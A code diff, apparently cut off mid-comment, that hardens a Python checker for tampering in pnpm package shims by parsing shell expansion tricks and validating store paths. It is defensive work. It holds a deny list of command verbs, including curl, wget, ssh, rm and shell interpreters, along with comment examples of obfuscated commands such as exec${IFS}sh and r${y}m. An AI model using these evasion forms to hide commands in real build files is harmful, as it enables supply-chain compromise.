@@ -67,7 +67,7 @@ Modes
                       ``--strict`` upgrades. Only ``verify`` reports these:
                       wt_new's creation step and a manual call; ``sweep`` and
                       the post-checkout hook link caches and never verify.
-  selftest            offline assertions on a throwaway fixture (206; the
+  selftest            offline assertions on a throwaway fixture (346; the
                       version-identity cases stand in for easy-hydro #190
                       R4 — symlinked manifest 0.55.539 against the worktree's
                       own lockfile 0.55.540 — and pin both rc lanes:
@@ -254,11 +254,20 @@ def shim_integrity(main: str) -> list[str]:
     that, the body before the target line may not run anything the generator
     never writes: a delete, a download, an interpreter, a chmod, an install.
 
-    What is read: a file that starts with ``#!`` and then with ``#!/bin/sh`` or
-    names ``$basedir``. Anything else under ``.bin`` is not a package shim and is
-    not read as shell, so a symlink to a native binary (the way pnpm links
-    esbuild) and a script with an interpreter line of its own are left alone.
+    What is read: a file whose first two bytes are ``#!`` and whose interpreter
+    token, resolved the way the kernel resolves a path, has ``sh`` as its
+    basename -- a doubled slash, a dot segment, a parent segment, a relative
+    climb, optional whitespace and a NUL cut all resolve to that -- or a file
+    that starts with ``#!`` and names ``$basedir``. Anything else under ``.bin`` is
+    not a package shim and is not read as shell, so a symlink to a native
+    binary (the way pnpm links esbuild) and a script whose kernel interpreter
+    resolves to something else (``#!/usr/bin/env node``, ``#!/bin/bash``) are left alone.
     """
+    # A reading that carries this marker could not be reduced within the
+    # walk bounds; the caller refuses the line rather than guess (the
+    # bounds used to return the UNRESOLVED body, which read as clean:
+    # rv400 c3-seam S1, sixteen empty forms before a default hid the rm).
+    _UNREADABLE = chr(0)
     problems: list[str] = []
     main_depth = main.rstrip(os.sep).count(os.sep)
     def _package_name(path: str) -> str | None:
@@ -299,6 +308,39 @@ def shim_integrity(main: str) -> list[str]:
         j += 2 if j < len(parts) and parts[j].startswith("@") else 1
         return "/".join(parts[j:])
 
+    def _store_shaped(path: str) -> bool:
+        """True when the path spells a pnpm store but is not one pnpm wrote.
+
+        A path is refused here when any `.pnpm` segment on it sits in a farm
+        that carries no install record -- a look-alike tree pnpm never wrote.
+        A `.pnpm` segment in a farm that does carry one is accepted: pnpm's
+        own truncation of long dependency names can leave a directory whose
+        name cannot be parsed back, and the entry tests that follow judge it.
+        """
+        parts = os.path.normpath(path).replace(os.sep, "/").split("/")
+        if ".pnpm" not in parts:
+            return False
+        return _store_package(path) is None
+
+
+    def _same_package_entry(got: str, want: str, judged: bool) -> bool:
+        """Whether an exec lands where the target line says it should.
+
+        With a record to compare against, that means the same package and the same
+        path inside it. Without one -- the target line is data, not a record -- the
+        exec is still held to landing in some store entry pnpm wrote: a generated
+        shim execs its own package, never a file beside it.
+        """
+        got_real = os.path.realpath(got)
+        if not judged:
+            return _store_package(got_real) is not None
+        name = _package_name(want)
+        return (name is not None
+                and _store_package(got_real) == name
+                and _package_name(got_real) == name
+                and _rel_in_package(got_real) == _rel_in_package(want))
+
+
     def _resolve_entry(raw: str, here: str) -> str:
         # The path token of a well-shaped exec line, with the generator's
         # directory variables substituted and the result made absolute.
@@ -332,43 +374,207 @@ def shim_integrity(main: str) -> list[str]:
             out.append(ch)
             i += 1
         text = "".join(out)
-        # a default, an alternate or an assignment value is syntax, not a word:
-        # ${x:-exec}, ${x:=exec} and ${x:+exec} all spell exec. The innermost
-        # brace is taken first, so a nested form reads as its inner value. A form
-        # that can be empty is read both ways: with empty_alternate on it is
-        # dropped and the word after it stands alone. A plain reference is
-        # dropped, braced or not.
-        while True:
-            m = re.search(r"\${([^{}]*)}", text)
-            if m is None:
+
+        # Resolve brace forms one at a time, finding each by BALANCED braces so
+        # two forms on one line are read as two (a greedy match glued
+        # x${IFS}rm${IFS}-f into one form and swallowed the rm). Inner forms
+        # inside a body are resolved first, so a nested ${y} in a default
+        # value is EMPTY (concatenated: r${y}m is rm). A PLAIN reference at
+        # top level is a word BOUNDARY, not nothing: IFS expands to
+        # whitespace (exec${IFS}sh is two words, exec and sh; x${IFS}rm is x
+        # then rm), and any reference may be empty, so the words either side
+        # stand alone. Dropping it glued execsh together and hid the exec
+        # (rv400 S1). A form that can be empty is read both ways: with
+        # empty_alternate on it is dropped and the word after it stands alone.
+        def _first_brace(s: str):
+            i = s.find("${")
+            if i < 0:
+                return None
+            depth = 0
+            j = i
+            while j < len(s):
+                if s.startswith("${", j):
+                    depth += 1
+                    j += 2
+                    continue
+                if s[j] == "}":
+                    depth -= 1
+                    if depth == 0:
+                        return (i, j + 1)
+                j += 1
+            return None
+
+        def _fold_bare(s: str, boundary: bool) -> str:
+            '''A bare $name reference.
+
+            EMPTY when boundary is off: it is concatenated into the word, so
+            r${y}m and ${x:-${y:-$z}rm} are rm. A word BOUNDARY when on: the
+            reference may expand to whitespace (IFS) or to nothing, so a
+            top-level reference is read BOTH ways by the caller.
+            '''
+            s = re.sub(r"\$[A-Za-z_][A-Za-z0-9_]*", " " if boundary else "", s)
+            return re.sub(r"\$[@0-9*!#?\\$-]", " " if boundary else "", s)
+
+        _value_re = re.compile(r"^([^:}]*)(:?)([-+=])(.*)$", re.S)
+        # Resolve one brace form and recurse into its body; every reference
+        # INSIDE a value is EMPTY (concatenated), whatever its nesting.
+        def _resolve_body(body: str, ea: bool, depth: int = 0) -> list[str]:
+            # A form resolves to ONE reading (its default value) or TWO (a plain
+            # reference may be whitespace or nothing); the caller fans them out.
+            # Depth is bounded and a too-deep body is UNREADABLE, never the
+            # unresolved text: without a cap a ~950-deep default nesting
+            # recursed until the interpreter gave up and verify crashed
+            # (rv400 fin2-seam S2); returning the body read as clean.
+            if depth > 32:
+                return [_UNREADABLE]
+            variants = [body]
+            for _ in range(8):
+                done = True
+                nxt: list[str] = []
+                for t in variants:
+                    fr2 = _first_brace(t)
+                    if fr2 is None:
+                        nxt.append(t)
+                        continue
+                    done = False
+                    a, b = fr2
+                    for inner in _resolve_body(t[a + 2 : b - 1], ea, depth + 1):
+                        nxt.append(t[:a] + inner + t[b:])
+                variants = nxt
+                if done:
+                    break
+            out: list[str] = []
+            for t in variants:
+                # A word operator (${x#word}, ${x%word}, ${x##}, ${x%%}) runs any
+                # substitution inside its word and yields the value, so the word
+                # is kept as a reading of its own (rv400 fin2-adv S1).
+                q = re.match(r"^([^:#%}]*)([:#%]{1,2})(.*)$", t, re.S)
+                if q is not None and q.group(2)[0] in "#%":
+                    # A word operator runs any substitution inside its word. The
+                    # generator never nests one there, so a word that carries a
+                    # substitution or a reference is refused rather than read.
+                    w = q.group(3)
+                    if "$" in w or chr(96) in w:
+                        out.append(_UNREADABLE)
+                    else:
+                        out.append(_fold_bare(w, False))
+                    continue
+                q = _value_re.match(t)
+                if q is None:
+                    out.extend([" ", ""])  # a plain reference: whitespace or nothing
+                    continue
+                keeps = q.group(2) == ":" and q.group(3) in "-="
+                out.append(_fold_bare(q.group(4), False) if (not ea or keeps) else " ")
+            return out
+
+        # A top-level plain reference has TWO readings: whitespace (IFS) and
+        # nothing (an unset name). Both are produced and both are scanned, so
+        # exec${IFS}sh reads as exec + sh and r${y}m as rm. A single reading
+        # always loses one of them (rv400 fin-adv S1).
+        # A substitution — $(...) or `...` — RUNS its content, and its output
+        # may be empty: r$(true)m is rm when true prints nothing, and the content
+        # itself runs. Both readings are produced: the content kept, and the form
+        # dropped. Padding the content with spaces instead read r true m and hid
+        # both the verb and the exec (rv400 c3-mut S1).
+        _tick = re.compile(r"`([^`]*)`")
+        _cmdsub = re.compile(r"\$\(([^()]*)\)")
+        _seeds = [text]
+        # Each substitution on the line is independently kept or dropped: the
+        # fleet carries at most two per line (measured), so four readings cover
+        # every combination, and two stacked ones can no longer concatenate a
+        # verb only when BOTH are kept (rv400 fin2-adv S1: $(echo r)$(echo m)).
+        for _pat in (_tick, _cmdsub):
+            _hits = list(_pat.finditer(text))
+            for _mask in range(1 << min(len(_hits), 2)):
+                _out = []
+                _pos = 0
+                for _k, _mm in enumerate(_hits[:2]):
+                    _out.append(text[_pos:_mm.start()])
+                    _out.append(" " + _mm.group(1) + " " if (_mask >> _k) & 1 else "")
+                    _pos = _mm.end()
+                _out.append(text[_pos:])
+                _seeds.append("".join(_out))
+        # THE FLEET BOUNDARY, measured per line over every shim in the workspace
+        # (10,138 substitutions, 10,949 backtick pairs, 2,218 shims): at most two
+        # backticks (one pair), two command substitutions, one brace form. A line
+        # past it is not a generator line; refused rather than read.
+        if (text.count(chr(96)) > 2 or text.count("$(") > 2
+                or len(re.findall(r"\$\{", text)) > 1):
+            return [_UNREADABLE]
+        # Two substitutions back to back — same kind or mixed — concatenate their
+        # OUTPUTS into one word, and the output of a substitution is anything: no
+        # per-pattern mask ever keeps one of each. The fleet nests its two and
+        # never stacks them.
+        if (")$(" in text or chr(96) + chr(96) in text
+                or ("$(" in text and chr(96) in text)):
+            return [_UNREADABLE]
+        # A substitution never touches a word character either (measured: 0 of
+        # 10,138 and 0 of 10,949 in the fleet are word-glued). Its output is
+        # anything, so $(echo ex)ec, r$(echo m) and `echo r`m spell a word no
+        # reading can name.
+        def _word_glued(m_):
+            a_, b_ = m_.start(), m_.end()
+            if b_ < len(text) and text[b_] == chr(34):
+                b_ += 1
+            if a_ > 0 and text[a_ - 1] == chr(34):
+                a_ -= 1
+            before = text[a_ - 1] if a_ > 0 else ""
+            after = text[b_] if b_ < len(text) else ""
+            return bool(re.match(r"\w", before)) or bool(re.match(r"\w", after))
+
+        if any(_word_glued(m_) for m_ in re.finditer(r"\$\([^()]*\)|`[^`]*`", text)):
+            return [_UNREADABLE]
+
+        _variants = list(_seeds)
+        for _round in range(16):
+            progressed = False
+            nxt = []
+            for t in _variants:
+                fr = _first_brace(t)
+                if fr is None:
+                    nxt.append(t)
+                    continue
+                progressed = True
+                i, j = fr
+                for body in _resolve_body(t[i + 2 : j - 1], empty_alternate):
+                    nxt.append(t[:i] + body + t[j:])
+            _variants = nxt
+            if not progressed:
                 break
-            q = re.match(r"^([^:}]*)(:?)([-+=])(.*)$", m.group(1))
-            if q is None:
-                text = text[:m.start()] + text[m.end():]
-                continue
-            keeps = q.group(2) == ':' and q.group(3) in '-='
-            if empty_alternate and not keeps:
-                text = text[:m.start()] + text[m.end():]
-            else:
-                text = text[:m.start()] + q.group(4) + text[m.end():]
-        return re.sub(r"\$[@0-9*!#?$-]", "", text)
+        else:
+            # sixteen rounds and still reducing: the line is beyond the walk
+            _variants = [_UNREADABLE]
+        # A bare top-level reference has the same two readings as a braced one
+        # (whitespace, or nothing): both are produced, so exec$IFS sh reads as
+        # exec + sh and r$y m as rm. The braced forms already fanned out inside
+        # _resolve_body; this is the unbraced half.
+        out = []
+        for t in _variants:
+            out.append(_fold_bare(t, True))
+            out.append(_fold_bare(t, False))
+        return out
 
 
     def _store_package(path: str) -> str | None:
         """The package a store directory holds, read from its own name.
 
         A real store entry is `.pnpm/<name>@<version>.../node_modules/<name>`:
-        the directory and the package under it agree. A scoped name is written
+        the directory and the package under it agree, and the farm around the
+        entry carries pnpm's own install record. A scoped name is written
         `@babel+core@7.29.13` in the directory and `@babel/core` under it, so
-        the plus is read as a slash. The version must be in the directory name; a
-        directory without one is not a store entry, and neither is a hoisted
-        `.pnpm/node_modules/<name>`. None when the path is not under a store at all.
+        the plus is read as a slash. A directory without a version is not a
+        store entry, neither is a hoisted `.pnpm/node_modules/<name>`, and
+        neither is a look-alike tree that pnpm never wrote into. None when the
+        path is not under a store at all.
         """
         parts = os.path.normpath(path).replace(os.sep, "/").split("/")
         marks = [k for k in range(1, len(parts)) if parts[k] == ".pnpm" and parts[k - 1] == "node_modules"]
         if not marks:
             return None
         i = marks[0]
+        if not (os.path.isfile(os.sep.join(parts[:i + 1] + ["lock.yaml"]))
+                or os.path.isfile(os.sep.join(parts[:i] + [".modules.yaml"]))):
+            return None
         if i + 3 >= len(parts) or parts[i + 2] != "node_modules":
             return None
         held = parts[i + 3]
@@ -376,17 +582,26 @@ def shim_integrity(main: str) -> list[str]:
             held = held + "/" + parts[i + 4]
         dirname = parts[i + 1]
         name = ("@" + dirname[1:].split("@", 1)[0]) if dirname.startswith("@") else dirname.split("@", 1)[0]
+        h = held.replace("/", "+")
         if held != name.replace("+", "/"):
-            return None
-        # The version follows the package's own at sign: a plain name has one, a scoped
-        # name has the scope's and then its own. What follows may carry a peer suffix with
-        # another at sign (vue@3.5.46_typescript@6.0.3), so only the first segment after
-        # that sign is read, and it must be there and must not open with another at sign.
+            # pnpm cuts a dep path it must hash to 87 characters and appends a
+            # 32-character lowercase hex hash, so the directory can spell only the
+            # head of the package name: accept it when the shape is exactly that
+            # and the head is a prefix of the name under node_modules, case kept
+            if not (len(dirname) == 120 and re.fullmatch(r"_[0-9a-f]{32}", dirname[87:])
+                    and h.startswith(dirname[:87])):
+                return None
+            return held
         bare = dirname[1:] if dirname.startswith("@") else dirname
         _, at, rest = bare.partition("@")
-        m = re.match(r"([^@_(]*)(.*)", rest)
+        m = re.match(r"([^@_]*)(.*)", rest)
         version, after = m.group(1), m.group(2)
-        # a peer suffix opens with an underscore or a paren, never with another at sign
+        # the cut can land right at the at sign: a 120-char name with a hex tail
+        if (not version and len(dirname) == 120 and re.fullmatch(r"_[0-9a-f]{32}", dirname[87:])
+                and dirname[:87] == name + "@"):
+            return held
+        # the version runs up to the peer suffix, and an at sign right after it
+        # is a forged name, not a version
         return held if at and version and not after.startswith("@") else None
 
     # Comment lines are not special-cased. Deciding where sh stops reading a
@@ -412,13 +627,33 @@ def shim_integrity(main: str) -> list[str]:
     plain_path = re.compile(r"[-+./0-9@_A-Za-z]+")
 
     # A verb is a finding wherever it appears as a word: at the start, after
-    # whitespace or a separator, after a bracket, an assignment or a redirect, or
-    # right after a quote (sh -c 'rm ...'). It may be given by path (/bin/rm).
-    _Q = chr(34) + chr(39) + chr(96) + chr(92) * 2  # quotes, backtick, a doubled backslash: kept out of the source literal
-    never = re.compile(
-        r"(?:^|[\s;|&()=>" + _Q + r"])(?:[^\s;|&()" + _Q + r"]*/)?"
-        r"(rm|mv|cp|ln|curl|wget|eval|python3?|perl|chmod|chown|tee|unlink|dd|install|sudo)"
-        r"(?![\w-])")
+    # whitespace or a separator, after a bracket, an assignment or a redirect,
+    # or right after a quote (sh -c 'rm ...'). It may be given by path (/bin/rm).
+    # The exec line is held to the whitelist above; everything ELSE in the body
+    # is read here, and the generator writes none of these words as a command,
+    # so there is no shape to exempt. install and source are matched as the bare
+    # word only, so a store path segment named source or install is not a verb.
+    _Q = chr(34) + chr(39) + chr(96) + chr(92) * 2
+    _lead = r"(?:^|[\s;|&()=>" + _Q + r"])"
+    _tail = r"(?![\w-])"
+    never = re.compile(_lead + r"(?:[^\s;|&()" + _Q + r"]*/)?(rm|mv|cp|ln|curl|wget|eval|python3?|perl|chmod|chown|tee|unlink|dd|sudo|trap|kill|env|nohup|xargs|npx|npm|pnpm|yarn|timeout|watch|ssh|scp|make|cargo|script|docker|podman|kubectl|systemctl|crontab|alias|unalias|builtin|whereis|xdg-open)" + _tail)
+    never_bare = re.compile(_lead + r"(install|source)" + _tail)
+    dot_source = re.compile(_lead + r"(\.)(?=[\s;|&()]+[^\s;|&()])")
+    # Any shell word on a body line runs a script: with an argument it runs the
+    # file the argument names, with none it reads one from stdin (cat x | sh).
+    # The generator never writes one on a body line, so there is no operand
+    # shape to judge: the word is the finding.
+    shell_run = re.compile(_lead + r"((?:[^\s;|&()" + _Q + r"]*/)?(?:ba|da)?sh)" + _tail)
+    # The ONE prose in the fleet that names a shell word: pnpm own comment about
+    # the bash macOS ships as sh (two phrasings across pnpm versions). Matched
+    # as the exact line, not as a shape a command line can borrow.
+    _pnpm_bash_note = re.compile(
+        r"^[ " + chr(9) + r"]*#[ " + chr(9) + r"]*(?:The bash [0-9.]+ that macOS ships as sh answers \x60command -p -v\x60 from PATH\.|\x60command -p -v\x60 cannot tell, because the bash [0-9.]+ that macOS ships as sh|answers it from PATH\.)[ " + chr(9) + r"]*$")
+
+    def _verb_hit(code: str, line_is_pnpm_bash_note: bool):
+        if line_is_pnpm_bash_note:
+            return None
+        return never.search(code) or never_bare.search(code) or dot_source.search(code) or shell_run.search(code)
 
     for root, dirs, files in os.walk(main):
         depth = root.rstrip(os.sep).count(os.sep) - main_depth
@@ -447,7 +682,10 @@ def shim_integrity(main: str) -> list[str]:
                     text = open(shim, encoding="utf-8", errors="replace", newline="").read()
                 except OSError:
                     continue
-                if not text.startswith("#!/bin/sh") and "$basedir" not in text:
+                first = text.split(NL, 1)[0]
+                toks = first[2:].split()
+                interp = os.path.normpath(toks[0].split(chr(0), 1)[0]) if toks else ""
+                if not (os.path.basename(interp) == "sh" or "$basedir" in text):
                     continue
                 rel = os.path.relpath(shim, main)
                 if chr(0) in text:
@@ -481,7 +719,6 @@ def shim_integrity(main: str) -> list[str]:
                 if os.path.exists(want_real) and os.sep + ".pnpm" + os.sep not in want_real + os.sep:
                     problems.append("SHIM-INTEGRITY " + rel + ": its cmd-shim-target line names " + want + ", which resolves to " + want_real + " outside the pnpm store")
                     continue
-                exec_word = re.compile(r"(?<![\w./$@+-])exec(?![\w-])")
                 # A backslash at the end of a line joins it to the next with
                 # nothing in between: sh deletes both, so a word split across the
                 # join is one word, and reading the halves as separate words would
@@ -514,40 +751,199 @@ def shim_integrity(main: str) -> list[str]:
                     problems.append("SHIM-INTEGRITY " + rel + ": the cmd-shim-target line is not a plain path")
                 elif stripped.count("# cmd-shim-target=") > 1:
                     problems.append("SHIM-INTEGRITY " + rel + ": the cmd-shim-target line appears more than once")
+                elif not alone:
+                    problems.append("SHIM-INTEGRITY " + rel + ": the cmd-shim-target line is not a record; the generator ends the file with one")
 
-                lines = [raw for raw in body.split(NL) if any(exec_word.search(_word_text(raw, empty_alternate)) for empty_alternate in (False, True))]
+                def _readings(raw: str):
+                    out = []
+                    for ea in (False, True):
+                        out.extend(_word_text(raw, ea))
+                    return out
+
 
                 for n, line in enumerate(body.split(NL), 1):
+                    # A line the walk could not reduce within its bounds is
+                    # refused outright: returning the unresolved body read as
+                    # clean while sh still ran it (rv400 c3-seam S1).
+                    if any(_UNREADABLE in r for r in _readings(line)):
+                        problems.append("SHIM-INTEGRITY " + rel + ": line " + str(n) + " has more shell forms than the reader resolves; a package shim never does")
+                        break
                     # The verb scan reads the same line state as the exec scan: a line that
                     # opens inside a string is not a comment at its first hash, and sh runs
-                    # what follows it. Reading the stripped line here missed the verb half.
+                    # what follows it. The pnpm bash note is matched as the exact line.
+                    # The shebang on line 1 is the interpreter marker and the read gate
+                    # handles it; any later marker is read on what FOLLOWS it (s="a<newline>
+                    # #!"; rm x runs the rm).
+                    # A pure interpreter marker is a comment wherever it stands; a
+                    # marker with text after it is live text (s="a<newline>#!"; rm x).
+                    if re.fullmatch(r"[ \t]*#![^ \t]*[ \t\r]*", line):
+                        continue
+                    scan_line = line
+                    _m = re.match(r"^[ \t]*#![^ \t]*", line)
+                    if _m is not None:
+                        scan_line = line[_m.end():]
                     hit = None
-                    for empty_alternate in (False, True):
-                        code = _word_text(line, empty_alternate)
+                    for code in _readings(scan_line):
                         if not code:
                             continue
-                        hit = never.search(code)
+                        hit = _verb_hit(code, _pnpm_bash_note.match(line) is not None)
                         if hit:
                             break
                     if hit:
                         problems.append("SHIM-INTEGRITY " + rel + ": line " + str(n) + " runs " + hit.group(1) + "; a package shim never does (" + code.strip(" " + chr(9))[:60] + ")")
                         break
-                # Each exec line is held to the generator shape as a whole. The forms
-                # were measured over the 2166 real shims across every checkout and worktree present when this was written: exec, an
-                # optional interpreter (node, node.exe, or a quoted $basedir/node),
-                # one quoted path, and the argument list. Nothing else is in the
-                # shape, so a second command, a flag, an extra token, a redirect or
-                # an exec after a control word is refused without being told apart.
-                # Two slots the generator can write are left closed on purpose. A bin
-                # whose shebang carries arguments gives it a token to copy, and node
-                # flags such as --require=<file> load code (0 of the 11859 exec lines
-                # carry one). A package declaring engines.runtime gives it an absolute
-                # interpreter to run, and any executable is that shape (0 of 2575 exec
-                # lines over 56 trees carry one). Both open visibly when a real package
-                # needs them, and a reader can admit the exact flag or the exact node.
+
+                # The whitelist trusts $basedir, $basedir_abs and $basedir_win as
+                # tokens, so what binds them is part of the shape. The generator
+                # writes exactly these assignments (every pnpm generation in the
+                # fleet), and a body that rebinds one runs its own file through
+                # a byte-for-byte exec line (rv400wl-adv S0). Built at run time
+                # from character codes so no escape can drift between this
+                # source and the shim text.
+                _D = chr(36)
+                _Q, _SQ, _BS, _BT, DQ_ = chr(34), chr(39), chr(92), chr(96), chr(34)
+                _sed = _SQ + 's,' + _BS * 2 + ',/,g' + _SQ
+                _printf = _SQ + '%s' + _BS + 'n' + _SQ
+                _L = _Q + _D + 'link' + _Q
+                _0 = _Q + _D + '0' + _Q
+                _B = _Q + _D + 'basedir' + _Q
+                basedir_lines = {
+                    'link=' + _0,
+                    'basedir=' + _Q + _D + '{basedir%/*}' + _Q,
+                    'basedir=' + _Q + _D + 'basedir_abs' + _Q,
+                    'basedir_win=' + _Q + _D + 'basedir' + _Q,
+                    'basedir_win=' + _Q + _D + 'converted' + _Q,
+                    # the two converted derivations the generator writes
+                    'if converted=' + _D + '(command -p cygpath -w ' + _B + ' 2>/dev/null) && [ -n ' + _Q + _D + 'converted' + _Q + ' ]; then',
+                    'if converted=' + _D + '(command -p wslpath -w ' + _B + ' 2>/dev/null) && [ -n ' + _Q + _D + 'converted' + _Q + ' ]; then',
+                    'basedir_win=' + _BT + 'cygpath -w ' + _B + _BT,
+                    'basedir_win=' + _Q + _D + '(wslpath -w ' + _B + ' 2> /dev/null)' + _Q,
+                    'basedir=' + _D + '(run_helper printf ' + _printf + ' ' + _L + ' | run_helper sed -e ' + _sed + ')',
+                    'basedir=' + _D + '(command -p printf ' + _printf + ' ' + _L + ' | command -p sed -e ' + _sed + ')',
+                    'basedir=' + _D + '(echo ' + _L + ' | command -p sed -e ' + _sed + ')',
+                    'basedir=' + _D + '(dirname ' + _Q + _D + '(echo ' + _0 + ' | sed -e ' + _sed + ')' + _Q + ')',
+                    'basedir=' + _D + '(dirname ' + _Q + _D + '(echo ' + _L + ' | sed -e ' + _sed + ')' + _Q + ')',
+                    # the case-block forms of the same derivation
+                    '*\\\\*) basedir=$(run_helper printf \'%s\\n\' "$link" | run_helper sed -e \'s,\\\\,/,g\') ;;',
+                    '*) basedir=$link ;;',
+                }
+                _cd = 'basedir_abs=' + _D + '(CDPATH= cd -P -- ' + _B + ' && pwd -P)'
+                basedir_lines.update((_cd, _cd + ' || exit ' + _D + '?'))
+                # every other assignment the generator writes, measured across the fleet (≥100 each)
+                basedir_lines.update((
+                    '*)  link="$(dirname "$link")/$target" ;;',
+                    '*)  link="${link%/*}/$target" ;;',
+                    '*) link="./$link" ;;',
+                    '/*) helper_path=${helper_path:+$helper_path:}$dir ;;',
+                    '/*) link="$target" ;;',
+                    'PATH=${helper_path:-/}',
+                    'basedir="$basedir_abs"',
+                    'basedir="${basedir%/*}"',
+                    'basedir=$(command -p printf \'%s\\n\' "$link" | command -p sed -e \'s,\\\\,/,g\')',
+                    'basedir=$(dirname "$(echo "$0" | sed -e \'s,\\\\,/,g\')")',
+                    'basedir=$(dirname "$(echo "$link" | sed -e \'s,\\\\,/,g\')")',
+                    'basedir=$(run_helper printf \'%s\\n\' "$link" | run_helper sed -e \'s,\\\\,/,g\')',
+                    'basedir_abs=$(CDPATH= cd -P -- "$basedir" && pwd -P) || exit $?',
+                    'basedir_win="$(wslpath -w "$basedir" 2> /dev/null)"',
+                    'basedir_win="$basedir"',
+                    'basedir_win=`cygpath -w "$basedir"`',
+                    'caller_path=${PATH-}',
+                    'caller_path_set=${PATH+set}',
+                    'dir=${rest%%:*}',
+                    'exe=""',
+                    'exe=".exe"',
+                    'helper_path=',
+                    'hops=$((hops+1))',
+                    'hops=0',
+                    'if [ -n "$caller_path_set" ]; then PATH=$caller_path; else unset PATH; fi',
+                    'if converted=$(command -p cygpath -w "$basedir" 2>/dev/null) && [ -n "$converted" ]; then',
+                    'if converted=$(command -p wslpath -w "$basedir" 2>/dev/null) && [ -n "$converted" ]; then',
+                    'link="$0"',
+                    'msys=""',
+                    'msys="true"',
+                    'rest=$caller_path:',
+                    'rest=${rest#*:}',
+                    'target=$(command -p readlink "$link")',
+                    'target=$(readlink "$link")',
+                    'target=$(run_helper readlink "$link")',
+                ))
+                # NODE_PATH carries machine paths, so the generator two lines are matched by shape
+                _NODE_PATH_SHAPE = r"export NODE_PATH=[^;|&`(){]*"
+                _body_lines = [r_.strip(" " + chr(9)) for r_ in body.split(NL)]
+                _BOUND = "link|helper_path|caller_path|caller_path_set|rest|dir|hops|exe|msys|PATH|NODE_PATH|PS4|IFS|CDPATH|basedir|basedir_abs|basedir_win|converted|target"
+                _ASSIGN_RE = re.compile(r"(?<![\w$])(?:" + _BOUND + r")\s*[+]?=")
+                # The generator writes quoted values (basedir="..."), so an allowed line is
+                # exempt in both its raw and its quote-stripped reading; every binding form
+                # is matched on both readings too, since a quoted name is the same binding
+                # to sh (export 'basedir_abs'=/tmp/x). An array element is the name too.
+                _ALLOWED = basedir_lines | {x.replace(chr(34), "").replace(chr(39), "") for x in basedir_lines}
+
+                def _bind_hit(t):
+                    return (_ASSIGN_RE.search(t)
+                            or re.search(r"\{(?:" + _BOUND + r"):?=", t)
+                            or re.search(r"(?:^|[\s;|(&\\])(?:printf|read)[ \t]+-v[ \t]+\S+", t)
+                            or re.search(r"(?:^|[\s;|(&\\])(?:unset|export -n|readonly)[ \t]+[^;|&]*\b(?:" + _BOUND + r")\b", t)
+                            or re.search(r"(?:^|[\s;|(&\\])(?:read|mapfile)(?:[ \t]+-\w+(?:[ \t]+\w+)?)*[\s]+(?:" + _BOUND + r")(?:[\s;|&<>]|$)", t)
+                            or re.search(r"(?:^|[\s;|(&\\])(?:for|select)[\s]+(?:" + _BOUND + r")[\s;|&)]", t)
+                            or re.search(r"(?:^|[\s;|(&\\])(?:declare|typeset|local|export)[ \t]+-(?:n[a-z]*[ \t]+)*\w+[ \t]*=[ \t]*(?:" + _BOUND + r")\b", t)
+                            or re.search(r"(?:^|[\s;|(&\\])(?:" + _BOUND + r")\[[^\]]*\][ \t]*[+]?=", t)
+                            or re.search(r"(?:^|[\s;|(&\\])coproc[ \t]+(?:" + _BOUND + r")\b", t))
+
+                for raw_i, st in enumerate(_body_lines):
+                    # The binding is on the NAME, not on the line shape: any position and any
+                    # form — bare, export/readonly/declare, a prefix word, an if...then, a
+                    # subshell, read with or without options, mapfile, a for/select variable,
+                    # +=, a nameref, an assign-default, printf -v, an array element, a quoted
+                    # name. The generator own lines are the only exemption.
+                    if "# cmd-shim-target=" in st:
+                        st = st[:st.index("# cmd-shim-target=")]
+                        if not st.strip():
+                            continue
+                    st_nq = st.replace(chr(34), "").replace(chr(39), "")
+                    if (_bind_hit(st) or _bind_hit(st_nq)) and st not in _ALLOWED and st_nq not in _ALLOWED and not re.fullmatch(_NODE_PATH_SHAPE, st):
+                        problems.append("SHIM-INTEGRITY " + rel + ": an assignment to basedir the generator does not write (" + st[:60] + ")")
+                        break
+                    # The allowed lines call helpers by NAME (dirname, sed, echo, cd, pwd, cygpath,
+                    # wslpath, command, uname, printf, readlink, run_helper, [); a function
+                    # definition with one of those names anywhere in the body hijacks the allowed
+                    # line itself. The generator defines exactly one helper, run_helper, as these
+                    # three lines; any other definition, or a different run_helper, is refused.
+                    _RH_ALT = '  if [ -x "/usr/bin/$1" ] || [ -x "/bin/$1" ] || ! command -v "$1" >/dev/null 2>&1; then command -p "$@"; else command "$@"; fi'
+                    _RH = ('run_helper() {', '  if command -p -v "$1" >/dev/null 2>&1 || ! command -v "$1" >/dev/null 2>&1; then command -p "$@"; else command "$@"; fi', '}')
+                    if re.search(r"(?:^|[;|&(\s])function[ \t]+(?:dirname|sed|echo|cd|pwd|cygpath|wslpath|command|uname|printf|readlink|run_helper|\[)\b", st):
+                        problems.append("SHIM-INTEGRITY " + rel + ": a function named for a helper the generator calls (" + st[:60] + ")")
+                        break
+                    if st == _RH[0]:
+                        _j = raw_i + 1
+                        if _body_lines[_j] not in (_RH[1].strip(), _RH_ALT.strip()) or _body_lines[_j + 1] != _RH[2].strip():
+                            problems.append("SHIM-INTEGRITY " + rel + ": run_helper is not the generator definition")
+                            break
+                    elif re.search(r"(?:^|[;|&(\s])(?:dirname|sed|echo|cd|pwd|cygpath|wslpath|command|uname|printf|readlink|run_helper|\[)[ \t]*(?:\(|\{)", st) and st != _RH[0]:
+                        problems.append("SHIM-INTEGRITY " + rel + ": a function named for a helper the generator calls (" + st[:60] + ")")
+                        break
+                # THE WHITELIST.
+                #
+                #   exec  INTERPRETER?  ENTRY  "$@"?
+                #
+                # INTERPRETER is one of  "$basedir/node"  /  "$basedir/node.exe"  /
+                # node  /  node.exe  (the generator's own four). ENTRY is either
+                # "$basedir_abs/../<store path>" in one token, or "$basedir_win"/
+                # '../<store path>' split at the quote boundary (pnpm 12.29). A store
+                # path is [-+./0-9@_A-Za-z]: names, versions, peer suffixes, scope
+                # and platform separators. Nothing else is a generator line: any
+                # other character in the line is refused without being read as
+                # shell, so an obfuscated exec has no reading to hide behind.
                 exec_shape = re.compile(
-                    r"^exec(?: +(?:node(?:\.exe)?|\"\$basedir(?:_win)?/node(?:\.exe)?\")?)?"
-                    r" +\"(\$basedir(?:_abs|_win)?/[-+./0-9@_A-Za-z]*)\"(?: +\"\$@\")? *$")
+                    r'''^exec(?: *(?:"\$basedir/node(?:\.exe)?"|node(?:\.exe)?))? *(?:"(\$basedir(?:_abs|_win)?/[-+./0-9@_A-Za-z]+)"|"(\$basedir(?:_abs|_win)?)"/'([-+./0-9@_A-Za-z]+)')(?: *"\$@")? *$''')
+                # group(1) = a one-token entry, group(2)+group(3) = the split entry
+                # An exec line is any line that carries the exec WORD under any
